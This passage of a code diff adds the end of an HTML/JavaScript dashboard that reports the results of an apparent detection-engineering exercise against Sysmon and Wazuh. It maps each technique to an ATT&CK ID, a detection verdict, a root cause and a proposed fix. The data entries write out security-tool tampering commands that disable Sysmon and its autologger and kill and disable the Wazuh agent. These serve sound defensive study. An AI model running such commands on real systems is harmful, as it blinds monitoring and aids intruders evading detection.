+      cmd: 'sc config Sysmon64 start= disabled', did: 'SUCCEEDS, reboot-persistent. Command line matches 100216 once the rule is reachable.', why: 'Same sc.exe tamper family as 1F.', fix: 'Covered by 100216.' },
+
+    { id: '4E', phase: 4, name: 'Autologger Start=0 at SYSTEM', attck: 'T1562.006', v: 'missed', cause: 'Config Gap', reTested: true,
+      vFix: 'detected', ruleFix: '100408 lvl 13 (conditional)',
+      cmd: 'reg add HKLM\\SYSTEM\\…\\WMI\\Autologger\\EventLog-Sysmon /v Start /t REG_DWORD /d 0',
+      did: 'SUCCEEDS at SYSTEM (denied at local admin). 100408 fires while Sysmon is still alive to see the EID 13. After 4C unloads the driver there is no EID 13 left, so the combination is silent.',
+      why: 'The rule is real but conditional on ordering: unload first, then tamper, and it cannot fire.',
+      fix: 'Sequence-aware detection is not expressible in a single rule. The absence monitor covers the combined case.' },
+
+    { id: '4F', phase: 4, name: 'Kill the Wazuh agent', attck: 'T1562.001', v: 'missed', cause: 'Structural Gap',
+      cmd: 'taskkill /F /IM wazuh-agent.exe\nsc config WazuhSvc start= disabled',
+      did: '73 minutes of total silence. Delivery dropped to zero documents. Rule 504 did not fire.',
+      why: '504 keys the string "Agent disconnected", which a killed process never sends. The manager only observes absence, and nothing measures absence.',
+      fix: 'No rule can close this. The only control is per-agent-per-channel volume on the manager (B-spec): alert when a channel that normally emits goes silent.' }
+  ];
+
+  /* ── state ──────────────────────────────────────────── */
+  var S = { verdict: 'all', phase: 0, q: '' };
+
+  var $ = function (id) { return document.getElementById(id); };
+
+  /* ── helpers ────────────────────────────────────────── */
+  function esc(s) {
+    return String(s == null ? '' : s)
+      .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;')
+      .replace(/"/g, '&quot;');
+  }
+
+  var VLABEL = { detected: 'DETECTED', partial: 'PARTIAL', missed: 'MISSED', na: 'N/A' };
+  var VCLS   = { detected: 't-det', partial: 't-par', missed: 't-mis', na: 't-na' };
+
+  function tag(v) {
+    return '<span class="tag ' + (VCLS[v] || 't-na') + '">' + (VLABEL[v] || 'N/A') + '</span>';
+  }
+
+  /* effective verdict = corrected one when present */
+  function effective(t) { return t.vFix || t.v; }
+
+  function matches(t) {
+    if (S.phase && t.phase !== S.phase) return false;
+    if (S.verdict !== 'all') {
+      var e = effective(t);
+      if (S.verdict === 'detected' && e !== 'detected') return false;
+      if (S.verdict === 'partial'  && e !== 'partial')  return false;
+      if (S.verdict === 'missed'   && e !== 'missed')   return false;
+      if (S.verdict === 'na'       && e !== 'na')       return false;
+    }
+    if (S.q) {
+      var hay = [t.id, t.name, t.attck, t.rule, t.ruleFix, t.cause, t.cmd, t.did]
+        .join(' ').toLowerCase();
+      if (hay.indexOf(S.q) === -1) return false;
+    }
+    return true;
+  }
+
+  /* ── metrics ────────────────────────────────────────── */
+  function renderTiles() {
+    var n = DATA.length, c = { detected: 0, partial: 0, missed: 0, na: 0 };
+    DATA.forEach(function (t) { c[effective(t)] = (c[effective(t)] || 0) + 1; });
+    var rate = n ? Math.round(((c.detected + c.partial * 0.5) / n) * 100) : 0;
+    var conflicts = DATA.filter(function (t) { return t.vFix && t.vFix !== t.v; }).length;
+
+    $('tiles').innerHTML =
+      tile(n, 'Techniques', 'across 4 phases', 'var(--ink)') +
+      tile(c.detected, 'Detected', 'rule fired, verified', 'var(--det)') +
+      tile(c.partial, 'Partial', 'fired but under-graded', 'var(--par)') +
+      tile(c.missed, 'Missed', 'telemetry, no rule', 'var(--mis)') +
+      tile(rate + '%', 'Detection rate', 'partial = half credit', 'var(--ink)');
+
+    if (conflicts) {
+      $('conflictNote').hidden = false;
+      $('cfCount').textContent = conflicts;
+    }
+  }
+
+  function tile(n, label, sub, colour) {
+    return '<div class="tile"><div class="tn" style="color:' + colour + '">' + n +
+      '</div><div class="tl">' + label + '</div><div class="tsub">' + sub + '</div></div>';
+  }
+
+  /* ── timeline ───────────────────────────────────────── */
+  function stepHTML(t) {
+    var cls = 'step ' + effective(t) + ' clickable';
+    var v = effective(t);
+    var showBoth = t.vFix && t.vFix !== t.v;
+
+    var verdicts = showBoth
+      ? '<div class="vg"><span class="vlab">original</span>' + tag(t.v) + '</div>' +
+        '<span class="arrowmark">→</span>' +
+        '<div class="vg"><span class="vlab">verified</span>' + tag(t.vFix) + '</div>'
+      : '<div class="vg">' + tag(v) + '</div>';
+
+    var ruleTxt = showBoth
+      ? (t.ruleFix || '—')
+      : (t.rule || (t.ruleFix || '—'));
+
+    return '<div class="' + cls + '" data-id="' + esc(t.id) + '" tabindex="0" role="button">' +
+      '<div class="rid">' + esc(t.id) + '</div>' +
+      '<div>' +
+        '<div class="sname">' + esc(t.name) + '</div>' +
+        '<div class="smeta">' +
+          '<span class="chip">' + esc(t.attck) + '</span>' +
+          '<span class="chip rule">' + esc(ruleTxt) + '</span>' +
+          '<span class="cause ' + (CAUSES[t.cause] || '') + '">' + esc(t.cause) + '</span>' +
+        '</div>' +
+      '</div>' +
+      '<div class="verdicts">' + verdicts + '</div>' +
+    '</div>';
+  }
+
+  function renderTimeline() {
+    var host = $('timeline');
+    var out = '', any = false;
+
+    [1, 2, 3, 4].forEach(function (p) {
+      var rows = DATA.filter(function (t) { return t.phase === p && matches(t); });
+      if (!rows.length) return;
+      any = true;
+      out += '<section class="phase ' + PHASES[p].cls + '">' +
+        '<h2 class="phase-h"><span class="pdot"></span>' + esc(PHASES[p].name) +
+        ' <span class="pcount">' + rows.length + ' technique' + (rows.length === 1 ? '' : 's') +
+        '</span></h2>' + rows.map(stepHTML).join('') + '</section>';
+    });
+
+    host.innerHTML = any ? out : '<div class="empty">No technique matches these filters.</div>';
+
+    if (any) {
+      var steps = host.querySelectorAll('.step');
+      Array.prototype.forEach.call(steps, function (el, i) {
+        setTimeout(function () { el.classList.add('in'); }, Math.min(i * 60, 900));
+      });
+    }
+  }
+
+  function replay() {
+    var host = $('timeline');
+    var steps = host.querySelectorAll('.step');
+    Array.prototype.forEach.call(steps, function (el) { el.classList.remove('in'); });
+    Array.prototype.forEach.call(steps, function (el, i) {
+      setTimeout(function () { el.classList.add('in'); }, i * 60);
+    });
+  }
+
+  /* ── drawer ─────────────────────────────────────────── */
+  function openDetail(id) {
+    var t = null;
+    DATA.forEach(function (x) { if (x.id === id) t = x; });
+    if (!t) return;
+
+    var showBoth = t.vFix && t.vFix !== t.v;
+    $('dwKicker').textContent = 'Phase ' + t.phase + ' · ' + t.attck;
+    $('dwTitle').textContent = t.id + ' — ' + t.name;
+
+    var h = '';
+
+    h += '<div class="dlab">Command</div><div class="dcmd">' + esc(t.cmd) + '</div>';
+
+    h += '<div class="dlab">What the sensor recorded</div>' +
+         '<div class="dbody-t">' + esc(t.did) + '</div>';
+
+    h += '<div class="dlab">Verdict</div>';
+    if (showBoth) {
+      h += '<div class="drow">' +
+        '<div class="dbox no"><div class="dh">Original reading</div><p>' + esc(VLABEL[t.v]) +
+          (t.rule ? ' · ' + esc(t.rule) : '') + '</p></div>' +
+        '<div class="dbox yes"><div class="dh">Verified after re-test</div><p>' +
+          esc(VLABEL[t.vFix]) + (t.ruleFix ? ' · ' + esc(t.ruleFix) : '') + '</p></div>' +
+      '</div>';
+    } else {
+      var k = effective(t) === 'detected' ? 'yes'
+            : effective(t) === 'missed'   ? 'no' : 'mid';
+      h += '<div class="dbox ' + k + '"><div class="dh">' + esc(VLABEL[effective(t)]) +
+           '</div><p>' + esc(t.rule || t.ruleFix || 'no rule') +
+           (t.level ? ' · level ' + t.level : '') + '</p></div>';
+    }
+
+    h += '<div class="dlab">Root cause — ' + esc(t.cause) + '</div>' +
+         '<div class="dbody-t">' + esc(t.why) + '</div>';
+
+    h += '<div class="dlab">What would fix it</div>' +
+         '<div class="dbody-t">' + esc(t.fix) + '</div>';
+
+    $('dwBody').innerHTML = h;
+    $('scrim').classList.add('on');
+    $('drawer').classList.add('on');
+    $('drawer').setAttribute('aria-hidden', 'false');
+  }
+
+  function closeDetail() {
+    $('scrim').classList.remove('on');
+    $('drawer').classList.remove('on');
+    $('drawer').setAttribute('aria-hidden', 'true');
+  }
+
+  /* ── wiring ─────────────────────────────────────────── */
+  function wire() {
+    var fbar = $('filters');
+    fbar.addEventListener('click', function (e) {
+      var b = e.target.closest('.fbtn');
+      if (!b) return;
+      if (b.hasAttribute('data-p')) {
+        S.phase = Number(b.getAttribute('data-p'));
+        Array.prototype.forEach.call(
+          fbar.querySelectorAll('[data-p]'),
+          function (x) { x.classList.toggle('on', x === b); });
+      } else if (b.hasAttribute('data-f')) {
+        S.verdict = b.getAttribute('data-f');
+        Array.prototype.forEach.call(
+          fbar.querySelectorAll('[data-f]'),
+          function (x) { x.classList.toggle('on', x === b); });
+      }
+      renderTimeline();
+    });
+
+    $('search').addEventListener('input', function (e) {
+      S.q = e.target.value.trim().toLowerCase();
+      renderTimeline();
+    });
+
+    $('timeline').addEventListener('click', function (e) {
+      var s = e.target.closest('.step');
+      if (s) openDetail(s.getAttribute('data-id'));
+    });
+    $('timeline').addEventListener('keydown', function (e) {
+      if (e.key !== 'Enter' && e.key !== ' ') return;
+      var s = e.target.closest('.step');
+      if (s) { e.preventDefault(); openDetail(s.getAttribute('data-id')); }
+    });
+
+    $('dwClose').addEventListener('click', closeDetail);
+    $('scrim').addEventListener('click', closeDetail);
+    document.addEventListener('keydown', function (e) {
+      if (e.key === 'Escape') closeDetail();
+    });
+
+    $('replayBtn').addEventListener('click', replay);
+    $('resetBtn').addEventListener('click', function () {
+      S.verdict = 'all'; S.phase = 0; S.q = '';
+      $('search').value = '';
+      Array.prototype.forEach.call(
+        $('filters').querySelectorAll('.fbtn'),
+        function (x) { x.classList.toggle('on', x.getAttribute('data-f') === 'all' || x.getAttribute('data-p') === '0'); });
+      renderTimeline();
+    });
+  }
+
+  function init() {
+    renderTiles();
+    renderTimeline();
+    wire();
+  }
+
+  if (document.readyState === 'loading') {
+    document.addEventListener('DOMContentLoaded', init);
+  } else {
+    init();
+  }
+})();
+
+</script>
+</body>
+</html>
